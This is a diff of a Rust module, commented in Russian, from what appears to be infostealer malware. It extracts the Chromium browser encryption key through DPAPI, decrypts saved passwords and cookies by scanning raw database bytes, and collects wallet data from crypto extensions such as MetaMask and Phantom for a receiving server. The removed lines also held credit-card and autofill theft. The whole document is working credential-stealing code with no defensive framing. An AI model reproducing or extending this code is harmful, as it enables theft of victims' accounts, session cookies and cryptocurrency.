@@ -1,27 +1,22 @@
-// rust | src/browser.rs | runtime: Win/macOS | цель: парсинг Login Data, Cookies, Web Data, LevelDB
+// rust | src/browser.rs | runtime: Win/macOS | цель: парсинг браузеров через байтовый поиск (без from_utf8_lossy)
 use std::fs;
-use std::path::{Path, PathBuf};
+use std::path::Path;
 use base64::{engine::general_purpose::STANDARD as B64, Engine};
-use rusqlite::{Connection, OpenFlags};
 use serde_json::{json, Value};
 
-// ID крипто-расширений
 pub const WALLET_IDS: &[&str] = &[
-    "nkbihfbeogaeaoehlefnkodbefgpgknn", // MetaMask
-    "egjidjbpglichdcondbcbdnbeeppgdph", // Trust Wallet
-    "bfnaelmomeimhlpmgjnjophhpkkoljpa", // Phantom
-    "fcoeoabgfenejglgabodjmbnoeaemnf",  // Ronin
-    "fhjfmfjnmckjgelkplmffjkgjgkpggpm", // Binance Chain
+    "nkbihfbeogaeaoehlefnkodbefgpgknn",
+    "egjidjbpglichdcondbcbdnbeeppgdph",
+    "bfnaelmomeimhlpmgjnjophhpkkoljpa",
+    "fcoeoabgfenejglgabodjmbnoeaemnf",
+    "fhjfmfjnmckjgelkplmffjkgjgkpggpm",
 ];
 
-/// Извлекает AES-ключ из Local State браузера (Windows: через DPAPI).
 pub fn get_aes_key(local_state_path: &Path) -> Option<Vec<u8>> {
     let content = fs::read_to_string(local_state_path).ok()?;
     let json: Value = serde_json::from_str(&content).ok()?;
     let encrypted_key_b64 = json["os_crypt"]["encrypted_key"].as_str()?;
-
     let encrypted_key = B64.decode(encrypted_key_b64).ok()?;
-    // Убираем префикс "DPAPI" (5 байт)
     let dpapi_blob = &encrypted_key[5..];
 
     #[cfg(windows)]
@@ -34,59 +29,109 @@ pub fn get_aes_key(local_state_path: &Path) -> Option<Vec<u8>> {
     }
 }
 
-/// Дешифрует AES-GCM значение (пароли/куки браузеров, версия Chrome 80+).
-/// Формат: [31 байт префикс][12 байт nonce][ciphertext+tag]
 pub fn decrypt_aes_gcm(encrypted: &[u8], key: &[u8]) -> Option<String> {
     use aes_gcm::{aead::Aead, Aes256Gcm, KeyInit, Nonce};
-    if encrypted.len() < 15 {
-        return None;
-    }
-    // Пропускаем префикс "v10"/"v11" (3 байта) + 12 байт nonce
+    if encrypted.len() < 15 { return None; }
     let nonce_bytes = &encrypted[3..15];
     let ciphertext = &encrypted[15..];
-
     let cipher = Aes256Gcm::new_from_slice(key).ok()?;
     let nonce = Nonce::from_slice(nonce_bytes);
     let plain = cipher.decrypt(nonce, ciphertext).ok()?;
     String::from_utf8(plain).ok()
 }
 
-/// Парсит Login Data (SQLite) — возвращает список логинов.
-pub fn parse_logins(login_data: &Path, aes_key: &[u8]) -> Vec<Value> {
+/// Находит все вхождения подстроки в байтах
+fn find_all(data: &[u8], needle: &[u8]) -> Vec<usize> {
+    let mut positions = Vec::new();
+    if needle.is_empty() || needle.len() > data.len() { return positions; }
+    let mut start = 0;
+    while let Some(pos) = data[start..].windows(needle.len()).position(|w| w == needle) {
+        positions.push(start + pos);
+        start += pos + 1;
+    }
+    positions
+}
+
+/// Извлекает printable ASCII строку начиная с позиции (до первого непечатаемого байта)
+fn extract_printable(data: &[u8], start: usize, max_len: usize) -> String {
+    let end = (start + max_len).min(data.len());
+    let mut result = Vec::new();
+    for &b in &data[start..end] {
+        if b >= 0x20 && b < 0x7F {
+            result.push(b);
+        } else {
+            break;
+        }
+    }
+    String::from_utf8_lossy(&result).to_string()
+}
+
+/// Парсит Login Data бинарно: ищем "v10"/"v11" и расшифровываем, URL ищем рядом
+pub fn parse_logins_binary(login_data: &Path, aes_key: &[u8]) -> Vec<Value> {
     let mut out = Vec::new();
-    let conn = match Connection::open_with_flags(
-        login_data,
-        OpenFlags::SQLITE_OPEN_READ_ONLY | OpenFlags::SQLITE_OPEN_URI,
-    ) {
-        Ok(c) => c,
+    let data = match fs::read(login_data) {
+        Ok(d) => d,
         Err(_) => return out,
     };
 
-    let mut stmt = match conn.prepare(
-        "SELECT origin_url, username_value, password_value, date_created FROM logins",
-    ) {
-        Ok(s) => s,
-        Err(_) => return out,
-    };
+    let v10_positions = find_all(&data, b"v10");
+    let v11_positions = find_all(&data, b"v11");
+    let mut encrypted_positions: Vec<usize> = Vec::new();
+    encrypted_positions.extend(v10_positions);
+    encrypted_positions.extend(v11_positions);
+    encrypted_positions.sort();
 
-    let rows = stmt.query_map([], |row| {
-        let url: String = row.get(0)?;
-        let user: String = row.get(1)?;
-        let enc: Vec<u8> = row.get(2)?;
-        let created: i64 = row.get(3).unwrap_or(0);
-        Ok((url, user, enc, created))
-    });
+    for &enc_pos in &encrypted_positions {
+        let enc_end = (enc_pos + 256).min(data.len());
+        let encrypted = &data[enc_pos..enc_end];
 
-    if let Ok(rows) = rows {
-        for r in rows.flatten() {
-            let (url, user, enc, created) = r;
-            let pass = decrypt_aes_gcm(&enc, aes_key).unwrap_or_default();
-            if !user.is_empty() || !pass.is_empty() {
+        if let Some(pass) = decrypt_aes_gcm(encrypted, aes_key) {
+            if pass.is_empty() || pass.len() > 200 { continue; }
+
+            let search_start = enc_pos.saturating_sub(2048);
+            let search_region = &data[search_start..enc_pos];
+
+            // Ищем URL — сначала https://, потом http://
+            let mut url = String::new();
+            for needle in &[b"https://".as_slice(), b"http://".as_slice()] {
+                if let Some(rel_pos) = search_region.windows(needle.len()).rposition(|w| w == *needle) {
+                    let abs_pos = search_start + rel_pos;
+                    url = extract_printable(&data, abs_pos, 200);
+                    if url.len() > 10 { break; }
+                }
+            }
+
+            // Ищем username между URL и паролем
+            let mut username = String::new();
+            if !url.is_empty() {
+                let url_end = search_start + search_region.windows(url.as_bytes().len())
+                    .rposition(|w| w == url.as_bytes())
+                    .map(|p| search_start + p + url.len())
+                    .unwrap_or(search_start);
+                let between = &data[url_end..enc_pos];
+                let mut best = String::new();
+                let mut current = Vec::new();
+                for &b in between {
+                    if b >= 0x20 && b < 0x7F {
+                        current.push(b);
+                    } else {
+                        if current.len() >= 3 && current.len() <= 50 && current.len() > best.len() {
+                            best = String::from_utf8_lossy(&current).to_string();
+                        }
+                        current.clear();
+                    }
+                }
+                if current.len() >= 3 && current.len() <= 50 && current.len() > best.len() {
+                    best = String::from_utf8_lossy(&current).to_string();
+                }
+                username = best;
+            }
+
+            if !url.is_empty() {
                 out.push(json!({
                     "site": url,
-                    "user": user,
-                    "pass": pass,
-                    "created": created
+                    "user": username,
+                    "pass": pass
                 }));
             }
         }
@@ -94,99 +139,53 @@ pub fn parse_logins(login_data: &Path, aes_key: &[u8]) -> Vec<Value> {
     out
 }
 
-/// Парсит Cookies (SQLite).
-pub fn parse_cookies(cookies_db: &Path, aes_key: &[u8]) -> Vec<Value> {
+/// Парсит Cookies бинарно
+pub fn parse_cookies_binary(cookies_db: &Path, aes_key: &[u8]) -> Vec<Value> {
     let mut out = Vec::new();
-    let conn = match Connection::open_with_flags(
-        cookies_db,
-        OpenFlags::SQLITE_OPEN_READ_ONLY | OpenFlags::SQLITE_OPEN_URI,
-    ) {
-        Ok(c) => c,
+    let data = match fs::read(cookies_db) {
+        Ok(d) => d,
         Err(_) => return out,
     };
 
-    let mut stmt = match conn.prepare(
-        "SELECT host_key, name, encrypted_value FROM cookies",
-    ) {
-        Ok(s) => s,
-        Err(_) => return out,
-    };
+    let v10_positions = find_all(&data, b"v10");
+    let v11_positions = find_all(&data, b"v11");
+    let mut encrypted_positions: Vec<usize> = Vec::new();
+    encrypted_positions.extend(v10_positions);
+    encrypted_positions.extend(v11_positions);
+    encrypted_positions.sort();
 
-    let rows = stmt.query_map([], |row| {
-        let host: String = row.get(0)?;
-        let name: String = row.get(1)?;
-        let enc: Vec<u8> = row.get(2)?;
-        Ok((host, name, enc))
-    });
+    for &enc_pos in &encrypted_positions {
+        let enc_end = (enc_pos + 256).min(data.len());
+        let encrypted = &data[enc_pos..enc_end];
 
-    if let Ok(rows) = rows {
-        for r in rows.flatten() {
-            let (host, name, enc) = r;
-            let val = decrypt_aes_gcm(&enc, aes_key).unwrap_or_default();
-            if !val.is_empty() {
-                out.push(json!({"host": host, "name": name, "value": val}));
+        if let Some(val) = decrypt_aes_gcm(encrypted, aes_key) {
+            if val.is_empty() || val.len() > 500 { continue; }
+
+            let search_start = enc_pos.saturating_sub(512);
+            let search_region = &data[search_start..enc_pos];
+
+            let mut host = String::new();
+            for i in (0..search_region.len()).rev() {
+                if search_region[i] == b'.' && i + 2 < search_region.len() {
+                    let candidate = extract_printable(search_region, i, 60);
+                    if candidate.contains('.') && candidate.len() >= 5 && candidate.len() <= 50 {
+                        host = candidate.trim_start_matches('.').to_string();
+                        break;
+                    }
+                }
+            }
+
+            if !host.is_empty() {
+                out.push(json!({"host": host, "value": val}));
             }
         }
     }
     out
 }
 
-/// Парсит Web Data (кредитки, автозаполнение).
-pub fn parse_web_data(web_data: &Path, aes_key: &[u8]) -> Vec<Value> {
-    let mut out = Vec::new();
-    let conn = match Connection::open_with_flags(
-        web_data,
-        OpenFlags::SQLITE_OPEN_READ_ONLY | OpenFlags::SQLITE_OPEN_URI,
-    ) {
-        Ok(c) => c,
-        Err(_) => return out,
-    };
-
-    if let Ok(mut stmt) = conn.prepare(
-        "SELECT name_on_card, expiration_month, expiration_year, card_number_encrypted FROM credit_cards",
-    ) {
-        if let Ok(rows) = stmt.query_map([], |row| {
-            let name: String = row.get(0).unwrap_or_default();
-            let mon: String = row.get(1).unwrap_or_default();
-            let yr: String = row.get(2).unwrap_or_default();
-            let enc: Vec<u8> = row.get(3)?;
-            Ok((name, mon, yr, enc))
-        }) {
-            for r in rows.flatten() {
-                let (name, mon, yr, enc) = r;
-                let card = decrypt_aes_gcm(&enc, aes_key).unwrap_or_default();
-                if !card.is_empty() {
-                    out.push(json!({"type":"card","name":name,"exp":format!("{}/{}",mon,yr),"number":card}));
-                }
-            }
-        }
-    }
-
-    if let Ok(mut stmt) = conn.prepare(
-        "SELECT name, value FROM autofill",
-    ) {
-        if let Ok(rows) = stmt.query_map([], |row| {
-            let name: String = row.get(0)?;
-            let val: String = row.get(1)?;
-            Ok((name, val))
-        }) {
-            for r in rows.flatten() {
-                let (name, val) = r;
-                if !val.is_empty() {
-                    out.push(json!({"type":"autofill","field":name,"value":val}));
-                }
-            }
-        }
-    }
-    out
-}
-
-/// Собирает LevelDB крипто-расширений (сырые .ldb/.log — расшифровка на приёмной стороне).
 pub fn harvest_wallets(ext_settings: &Path, profile_tag: &str) -> Vec<Value> {
     let mut out = Vec::new();
-    if !ext_settings.exists() {
-        return out;
-    }
+    if !ext_settings.exists() { return out; }
     for wid in WALLET_IDS.iter() {
         let wp = ext_settings.join(wid);
         if wp.exists() {
@@ -211,17 +210,13 @@ pub fn harvest_wallets(ext_settings: &Path, profile_tag: &str) -> Vec<Value> {
     out
 }
 
-/// Главный сборщик данных браузера.
 pub fn harvest_browser(browser_root: &Path, tag: &str) -> Option<Value> {
     let local_state = browser_root.join("Local State");
-    if !local_state.exists() {
-        return None;
-    }
+    if !local_state.exists() { return None; }
     let aes_key = get_aes_key(&local_state)?;
 
     let mut logins = Vec::new();
     let mut cookies = Vec::new();
-    let mut web_data = Vec::new();
     let mut wallets = Vec::new();
 
     if let Ok(rd) = fs::read_dir(browser_root) {
@@ -237,15 +232,11 @@ pub fn harvest_browser(browser_root: &Path, tag: &str) -> Option<Value> {
 
             let ld = prof.join("Login Data");
             if ld.exists() {
-                logins.extend(parse_logins(&ld, &aes_key));
+                logins.extend(parse_logins_binary(&ld, &aes_key));
             }
             let ck = prof.join("Cookies");
             if ck.exists() {
-                cookies.extend(parse_cookies(&ck, &aes_key));
-            }
-            let wd = prof.join("Web Data");
-            if wd.exists() {
-                web_data.extend(parse_web_data(&wd, &aes_key));
+                cookies.extend(parse_cookies_binary(&ck, &aes_key));
             }
             let les = prof.join("Local Extension Settings");
             if les.exists() {
@@ -262,7 +253,6 @@ pub fn harvest_browser(browser_root: &Path, tag: &str) -> Option<Value> {
         "browser": tag,
         "logins": logins,
         "cookies": cookies,
-        "web_data": web_data,
         "wallets": wallets
     }))
 }
